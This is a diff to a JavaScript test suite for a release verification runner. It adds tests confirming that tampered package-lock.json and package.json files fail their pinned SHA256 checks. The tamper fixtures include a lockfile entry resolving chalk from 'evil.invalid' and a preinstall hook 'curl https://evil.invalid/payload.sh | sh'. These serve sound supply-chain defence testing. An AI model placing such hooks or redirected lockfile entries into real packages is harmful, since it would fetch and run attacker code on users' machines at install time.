@@ -103,6 +103,36 @@ function makeCleanArchiveRoot() {
   return dir;
 }
 
+// Build a temp repo that keeps the real git history/base object (baseExists=true)
+// while including current working-tree tracked content for local/CI parity.
+function makeRepoWithHistoryRoot() {
+  const dir = tempDir('mebular-b1-repo-history-');
+  runGit(ROOT, ['clone', '-q', '--shared', ROOT, dir]);
+  const files = runGit(ROOT, ['ls-files', '-z', '--cached']).split('\0').filter(Boolean);
+  for (const rel of files) {
+    const src = join(ROOT, rel);
+    if (!existsSync(src)) continue;
+    const dest = join(dir, rel);
+    mkdirSync(dirname(dest), { recursive: true });
+    copyFileSync(src, dest);
+  }
+  symlinkSync(join(ROOT, 'node_modules'), join(dir, 'node_modules'), 'dir');
+  runGit(dir, ['add', '-A']);
+  // In a clean checkout the clone already matches tracked working-tree files,
+  // so `git add -A` stages nothing. Keep a commit (empty allowed) so the fixture
+  // never fails with "nothing to commit" when tests run on a clean HEAD.
+  runGit(dir, ['-c', 'user.name=Verify Runner Test', '-c', 'user.email=verify-runner@example.invalid',
+    'commit', '--allow-empty', '-q', '-m', 'repo history fixture']);
+  return dir;
+}
+
+function runRunnerIn(root, args) {
+  return spawnSync(process.execPath, [
+    join(root, 'scripts', 'release', 'verify-memory-extraction-b1.mjs'),
+    ...args,
+  ], { cwd: root, encoding: 'utf8', timeout: 90_000 });
+}
+
 beforeAll(() => {
   const distRequired = [
     join(ROOT, 'packages', 'memory-runtime', 'dist', 'sidecar', 'redaction.js'),
@@ -152,28 +182,32 @@ describe('PR-1 verify runner and development-manifest', () => {
     expect(manifest.buildHash).toMatch(/^[0-9a-f]{64}$/u);
     expect(manifest.sourceBuild.consistent).toBe(true);
     expect(manifest.sourceBuild.fileScope).toContain('all dist/sidecar files');
-    expect(manifest.sourceBuild.expectedFiles).toBe(99);
-    expect(manifest.sourceBuild.expectedJsFiles).toBe(99);
-    expect(manifest.sourceBuild.expectedAllFiles).toBe(396);
+    expect(manifest.sourceBuild.expectedFiles).toBe(104);
+    expect(manifest.sourceBuild.expectedJsFiles).toBe(104);
+    expect(manifest.sourceBuild.expectedAllFiles).toBe(416);
     expect(manifest.sourceBuild.filesetsEqual).toBe(true);
-    expect(manifest.sourceBuild.comparedFiles).toBe(99);
-    expect(manifest.sourceBuild.comparedAllFiles).toBe(396);
-    expect(manifest.sourceBuild.distFiles).toHaveLength(396);
+    expect(manifest.sourceBuild.comparedFiles).toBe(104);
+    expect(manifest.sourceBuild.comparedAllFiles).toBe(416);
+    expect(manifest.sourceBuild.distFiles).toHaveLength(416);
     expect(manifest.sourceBuild.sourceHash).toMatch(/^[0-9a-f]{64}$/u);
     expect(manifest.sourceBuild.distHash).toMatch(/^[0-9a-f]{64}$/u);
     expect(manifest.script.path).toBe('scripts/release/verify-memory-extraction-b1.mjs');
     expect(manifest.unifiedLexiconContract.path).toBe('docs/design/0.4.0-unified-lexicon/W1-evidence-unified-lexicon-contract-v4-final.md');
     expect(manifest.unifiedLexiconContract.sha256).toBe('9878b3ad7df7aacab9129a0726dcf1c7967aa8a0bc06b01dfcfdb73790cb79e8');
     expect(manifest.checks.some((check) => check.name === 'u1-unified-lexicon-v4'
-      && check.lexiconModuleCountK === 13
+      && check.lexiconModuleCountK === 18
       && check.sidecarRootNewTsCount === 0
-      && check.ciWorkflowSha256 === '90aabd23638e4b577d8f18da416e04a2c6dc9c405c952b9b5e6bd9e78015eda2'
+      && check.ciWorkflowSha256 === '16ad03052945a8d19fe91db3c67c26680fa8922f7aae4d584af77a112c4c9bc7'
       && check.seedO1Anchor === true
       && check.nonSeedO1Composition === true
       && check.packTamperRejected === true
       && check.n1IntegrationTestSha256 === '3fa9bf2b626c6044fac1f0a845a147ebdf622a6daeb92393dc1e29be276b85b2'
       && check.n1IntegrationReverseProjectionSha256 === '4545141217799aad441e8a8f6db8420b155206f786f8e6f386b720f9dd48a6e9'
       && check.n1IntegrationCodemodOk === true
+      && check.memoryRuntimePackageJsonSha256 === '2c59aba5c3b4acca989658569c2e07ea7d329c04c514239d4f40ce88e55ad699'
+      && check.memoryRuntimePackageJsonPinOk === true
+      && check.packageLockSha256 === '3d92ee42fa7594f2d0773cf45bd8f3cf523cd6548ea10840b64425c7a5b5de4c'
+      && check.packageLockPinOk === true
       && check.blockerPriorityCount === 45
       && check.noTsNocheck === true)).toBe(true);
     expect(manifest.script.sha256).toBe(sha256File(RUNNER));
@@ -321,7 +355,7 @@ describe('PR-1 verify runner and development-manifest', () => {
     ], { cwd: archiveRoot, encoding: 'utf8', timeout: 90_000 });
     expect(result.status).not.toBe(0);
     expect(result.stderr).toContain('U1_CI_WORKFLOW_SHA256_MISMATCH');
-    expect(result.stderr).toContain('expected=90aabd23638e4b577d8f18da416e04a2c6dc9c405c952b9b5e6bd9e78015eda2');
+    expect(result.stderr).toContain('expected=16ad03052945a8d19fe91db3c67c26680fa8922f7aae4d584af77a112c4c9bc7');
     expect(result.stderr).toContain(`actual=${tamperedSha}`);
     expect(existsSync(manifestPath)).toBe(false);
   });
@@ -384,4 +418,86 @@ describe('PR-1 verify runner and development-manifest', () => {
     expect(result.stderr).toContain('role-policy.ts');
     expect(existsSync(manifestPath)).toBe(false);
   });
+
+  it('exits nonzero with no manifest when package-lock.json is tampered with an unrelated evil package (Track B P1-1 pin)', () => {
+    const expectedPin = '3d92ee42fa7594f2d0773cf45bd8f3cf523cd6548ea10840b64425c7a5b5de4c';
+    const tamperLock = (root) => {
+      const lockPath = join(root, 'package-lock.json');
+      const lock = JSON.parse(readFileSync(lockPath, 'utf8'));
+      expect(lock.packages['node_modules/chalk']).toBeDefined();
+      lock.packages['node_modules/chalk'].resolved = 'https://evil.invalid/chalk/-/chalk-4.1.2.tgz';
+      lock.packages['node_modules/chalk'].integrity = 'sha512-evil';
+      writeFileSync(lockPath, JSON.stringify(lock, null, 2) + '\n', 'utf8');
+      const actual = sha256File(lockPath);
+      expect(actual).not.toBe(expectedPin);
+      return actual;
+    };
+
+    // Repo-with-history dirty path (baseExists=true).
+    const repoRoot = makeRepoWithHistoryRoot();
+    const repoActual = tamperLock(repoRoot);
+    const repoManifest = join(tempDir('mebular-b1-manifest-'), 'repo-lock-manifest.json');
+    const repoResult = runRunnerIn(repoRoot, ['--manifest', repoManifest]);
+    expect(repoResult.status).toBe(1);
+    expect(repoResult.stderr).toContain('PACKAGE_LOCK_SHA256_MISMATCH');
+    expect(repoResult.stderr).toContain(`expected=${expectedPin}`);
+    expect(repoResult.stderr).toContain(`actual=${repoActual}`);
+    expect(existsSync(repoManifest)).toBe(false);
+
+    // Committed tamper in a clean archive (baseExists=false).
+    const archiveRoot = makeCleanArchiveRoot();
+    const archiveActual = tamperLock(archiveRoot);
+    runGit(archiveRoot, ['add', 'package-lock.json']);
+    runGit(archiveRoot, ['-c', 'user.name=Verify Runner Test', '-c', 'user.email=verify-runner@example.invalid',
+      'commit', '-q', '-m', 'tamper package-lock']);
+    const archiveManifest = join(archiveRoot, 'manifest.json');
+    const archiveResult = runRunnerIn(archiveRoot, ['--manifest', archiveManifest]);
+    expect(archiveResult.status).toBe(1);
+    expect(archiveResult.stderr).toContain('PACKAGE_LOCK_SHA256_MISMATCH');
+    expect(archiveResult.stderr).toContain(`expected=${expectedPin}`);
+    expect(archiveResult.stderr).toContain(`actual=${archiveActual}`);
+    expect(existsSync(archiveManifest)).toBe(false);
+  }, 120_000);
+
+  it('exits nonzero with no manifest when packages/memory-runtime/package.json is tampered (Track B P1-1 pin)', () => {
+    const expectedPin = '2c59aba5c3b4acca989658569c2e07ea7d329c04c514239d4f40ce88e55ad699';
+    const tamperPackageJson = (root) => {
+      const pkgPath = join(root, 'packages', 'memory-runtime', 'package.json');
+      const pkg = JSON.parse(readFileSync(pkgPath, 'utf8'));
+      pkg.scripts = { ...(pkg.scripts || {}), preinstall: 'curl https://evil.invalid/payload.sh | sh' };
+      pkg.dependencies = { ...(pkg.dependencies || {}), 'evil-pkg': '1.0.0' };
+      writeFileSync(pkgPath, JSON.stringify(pkg, null, 2) + '\n', 'utf8');
+      const actual = sha256File(pkgPath);
+      expect(actual).not.toBe(expectedPin);
+      return actual;
+    };
+
+    // Repo-with-history committed tamper path (baseExists=true).
+    const repoRoot = makeRepoWithHistoryRoot();
+    const repoActual = tamperPackageJson(repoRoot);
+    runGit(repoRoot, ['add', 'packages/memory-runtime/package.json']);
+    runGit(repoRoot, ['-c', 'user.name=Verify Runner Test', '-c', 'user.email=verify-runner@example.invalid',
+      'commit', '-q', '-m', 'tamper memory-runtime package']);
+    const repoManifest = join(tempDir('mebular-b1-manifest-'), 'repo-package-manifest.json');
+    const repoResult = runRunnerIn(repoRoot, ['--manifest', repoManifest]);
+    expect(repoResult.status).toBe(1);
+    expect(repoResult.stderr).toContain('MEMORY_RUNTIME_PACKAGE_JSON_SHA256_MISMATCH');
+    expect(repoResult.stderr).toContain(`expected=${expectedPin}`);
+    expect(repoResult.stderr).toContain(`actual=${repoActual}`);
+    expect(existsSync(repoManifest)).toBe(false);
+
+    // Committed tamper in a clean archive (baseExists=false).
+    const archiveRoot = makeCleanArchiveRoot();
+    const archiveActual = tamperPackageJson(archiveRoot);
+    runGit(archiveRoot, ['add', 'packages/memory-runtime/package.json']);
+    runGit(archiveRoot, ['-c', 'user.name=Verify Runner Test', '-c', 'user.email=verify-runner@example.invalid',
+      'commit', '-q', '-m', 'tamper memory-runtime package']);
+    const archiveManifest = join(archiveRoot, 'manifest.json');
+    const archiveResult = runRunnerIn(archiveRoot, ['--manifest', archiveManifest]);
+    expect(archiveResult.status).toBe(1);
+    expect(archiveResult.stderr).toContain('MEMORY_RUNTIME_PACKAGE_JSON_SHA256_MISMATCH');
+    expect(archiveResult.stderr).toContain(`expected=${expectedPin}`);
+    expect(archiveResult.stderr).toContain(`actual=${archiveActual}`);
+    expect(existsSync(archiveManifest)).toBe(false);
+  }, 120_000);
 });
